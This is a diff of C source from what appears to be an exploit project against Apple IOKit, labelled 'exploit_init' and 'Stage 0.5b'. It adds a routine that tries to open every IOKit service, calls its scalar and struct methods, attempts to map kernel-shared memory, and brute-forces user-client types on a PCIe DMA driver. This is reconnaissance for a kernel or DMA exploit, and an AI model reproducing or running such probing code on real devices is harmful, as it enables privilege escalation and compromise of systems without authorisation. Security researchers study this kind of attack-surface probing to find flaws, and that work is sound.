@@ -271,27 +271,138 @@ static void probe_smartio_deep(void)
         IOObjectRelease(iter);
     }
 
-    /* bonus: scan IOService plane for anything with "DMA" or "SmartIO" in class */
-    printf("[S05] === IOService plane grep for DMA/SmartIO classes ===\n");
-    io_iterator_t all_iter = 0;
-    if (IOServiceGetMatchingServices(MACH_PORT_NULL,
-            IOServiceMatching("IOService"), &all_iter) == KERN_SUCCESS) {
-        io_service_t s;
-        int found = 0;
-        while ((s = IOIteratorNext(all_iter)) != 0 && found < 200) {
-            io_name_t c = {0};
-            IOObjectGetClass(s, c);
-            if (strstr(c, "DMA") || strstr(c, "SmartIO") || strstr(c, "smartio") ||
-                strstr(c, "ASC") || strstr(c, "RTBuddy") || strstr(c, "SPU")) {
-                io_name_t n = {0};
-                IORegistryEntryGetName(s, n);
-                printf("[S05-GREP] class=\"%s\" name=\"%s\"\n", c, n);
-                found++;
+}
+
+/* ---- Probe 2b: broad IOKit scan — try to open EVERYTHING ---- */
+static void probe_iokit_broad(void)
+{
+    printf("[BROAD] === Scanning ALL IOKit services for openable ones ===\n");
+
+    io_iterator_t iter = 0;
+    kern_return_t kr = IOServiceGetMatchingServices(MACH_PORT_NULL,
+                            IOServiceMatching("IOService"), &iter);
+    if (kr != KERN_SUCCESS) {
+        printf("[BROAD] IOServiceGetMatchingServices FAILED: 0x%x\n", kr);
+        return;
+    }
+
+    io_service_t svc;
+    int total = 0, openable = 0;
+    while ((svc = IOIteratorNext(iter)) != 0) {
+        total++;
+        io_name_t cls = {0}, name = {0};
+        IOObjectGetClass(svc, cls);
+        IORegistryEntryGetName(svc, name);
+
+        for (uint32_t uctype = 0; uctype < 4; uctype++) {
+            io_connect_t conn = 0;
+            kr = IOServiceOpen(svc, mach_task_self(), uctype, &conn);
+            if (kr == KERN_SUCCESS && conn) {
+                openable++;
+                printf("[BROAD] OPEN! class=\"%s\" name=\"%s\" type=%u conn=0x%x\n",
+                       cls, name, uctype, conn);
+
+                /* dump properties */
+                CFMutableDictionaryRef props = NULL;
+                if (IORegistryEntryCreateCFProperties(svc, &props, kCFAllocatorDefault, 0) == KERN_SUCCESS && props) {
+                    CFIndex pcnt = CFDictionaryGetCount(props);
+                    printf("[BROAD]   props: %lld keys\n", (long long)pcnt);
+                    const void *pkeys[32], *pvals[32];
+                    CFIndex pd = pcnt > 32 ? 32 : pcnt;
+                    CFDictionaryGetKeysAndValues(props, pkeys, pvals);
+                    for (CFIndex pi = 0; pi < pd; pi++) {
+                        char pk[128] = "?";
+                        CFStringRef pks = (CFStringRef)pkeys[pi];
+                        if (pks && CFGetTypeID(pks) == CFStringGetTypeID())
+                            CFStringGetCString(pks, pk, sizeof(pk), kCFStringEncodingUTF8);
+                        smio_dump_value(pk, pvals[pi], 0);
+                    }
+                    CFRelease(props);
+                }
+
+                /* parent */
+                io_registry_entry_t parent = 0;
+                if (IORegistryEntryGetParentEntry(svc, "IOService", &parent) == KERN_SUCCESS && parent) {
+                    io_name_t pn = {0}, pc = {0};
+                    IORegistryEntryGetName(parent, pn);
+                    IOObjectGetClass(parent, pc);
+                    printf("[BROAD]   parent: name=\"%s\" class=\"%s\"\n", pn, pc);
+                    IOObjectRelease(parent);
+                }
+
+                /* probe scalar methods 0–15 */
+                for (uint32_t sel = 0; sel < 16; sel++) {
+                    uint64_t out[4] = {0};
+                    uint32_t out_cnt = 4;
+                    kr = IOConnectCallScalarMethod(conn, sel, NULL, 0, out, &out_cnt);
+                    if (kr == KERN_SUCCESS) {
+                        printf("[BROAD]   sel[%u] OK cnt=%u", sel, out_cnt);
+                        for (uint32_t oi = 0; oi < out_cnt; oi++)
+                            printf(" 0x%llx", (unsigned long long)out[oi]);
+                        printf("\n");
+                    } else if (kr != 0xe00002c7 && kr != 0xe00002c2 && kr != 0xe00002c9) {
+                        printf("[BROAD]   sel[%u] = 0x%x (%s)\n", sel, kr, mach_error_string(kr));
+                    }
+                }
+
+                /* probe struct method 0 */
+                char sbuf[256] = {0};
+                size_t ssz = sizeof(sbuf);
+                kr = IOConnectCallStructMethod(conn, 0, NULL, 0, sbuf, &ssz);
+                if (kr == KERN_SUCCESS && ssz > 0) {
+                    printf("[BROAD]   struct[0] OK sz=%zu ", ssz);
+                    smio_print_hex((uint8_t *)sbuf, ssz > 64 ? 64 : ssz);
+                }
+
+                /* try getting mapped memory */
+                for (uint32_t mtype = 0; mtype < 4; mtype++) {
+                    mach_vm_address_t addr = 0;
+                    mach_vm_size_t size = 0;
+                    kr = IOConnectMapMemory64(conn, mtype, mach_task_self(),
+                                              &addr, &size, kIOMapAnywhere);
+                    if (kr == KERN_SUCCESS && addr && size) {
+                        printf("[BROAD]   MAP type=%u addr=0x%llx size=0x%llx\n",
+                               mtype, (unsigned long long)addr, (unsigned long long)size);
+                        IOConnectUnmapMemory64(conn, mtype, mach_task_self(), addr);
+                    }
+                }
+
+                IOServiceClose(conn);
+                break;
             }
-            IOObjectRelease(s);
         }
-        IOObjectRelease(all_iter);
-        if (found == 0) printf("[S05-GREP] no DMA/SmartIO/ASC classes found\n");
+        IOObjectRelease(svc);
+    }
+    IOObjectRelease(iter);
+    printf("[BROAD] === Scanned %d services, %d openable ===\n", total, openable);
+
+    /* deep scan AppleT6020PCIePIODMA — types 0–31 */
+    printf("[BROAD] === Deep scan: AppleT6020PCIePIODMA types 0-31 ===\n");
+    CFMutableDictionaryRef dm = IOServiceMatching("AppleT6020PCIePIODMA");
+    if (dm) {
+        io_iterator_t di = 0;
+        if (IOServiceGetMatchingServices(MACH_PORT_NULL, dm, &di) == KERN_SUCCESS) {
+            io_service_t ds;
+            while ((ds = IOIteratorNext(di)) != 0) {
+                io_name_t dn = {0};
+                IORegistryEntryGetName(ds, dn);
+                printf("[BROAD-PCIE] name=\"%s\"\n", dn);
+                for (uint32_t t = 0; t < 32; t++) {
+                    io_connect_t c = 0;
+                    kr = IOServiceOpen(ds, mach_task_self(), t, &c);
+                    if (kr == KERN_SUCCESS && c) {
+                        printf("[BROAD-PCIE]   TYPE %u OPEN! conn=0x%x\n", t, c);
+                        IOServiceClose(c);
+                    } else if (kr != 0xe00002c7 && kr != 0xe00002c2) {
+                        printf("[BROAD-PCIE]   TYPE %u: 0x%x (%s)\n", t, kr, mach_error_string(kr));
+                    }
+                }
+                IOObjectRelease(ds);
+            }
+            IOObjectRelease(di);
+        }
+    } else {
+        printf("[BROAD-PCIE] IOServiceMatching returned NULL\n");
     }
 }
 
@@ -412,14 +523,11 @@ int exploit_init(const char *flavor)
     int ncand = probe_devtree_memmap(candidates, 8);
     printf("[SmartIO] Carveout candidates: %d\n", ncand);
 
-    printf("\n[SmartIO] --- Probe 2: Deep SmartIO scan (types 0-31) ---\n");
-    probe_smartio_deep();
-
-    printf("\n[SmartIO] --- Probe 3: DeviceTree arm-io ---\n");
-    probe_devtree_smartio();
+    printf("\n[SmartIO] --- Probe 2: Broad IOKit scan (open everything) ---\n");
+    probe_iokit_broad();
 
     printf("\n============================================\n");
-    printf("[SmartIO] Stage 0.5 complete\n");
+    printf("[SmartIO] Stage 0.5b complete\n");
     printf("[SmartIO] Send FULL log for analysis.\n");
     printf("============================================\n");
 
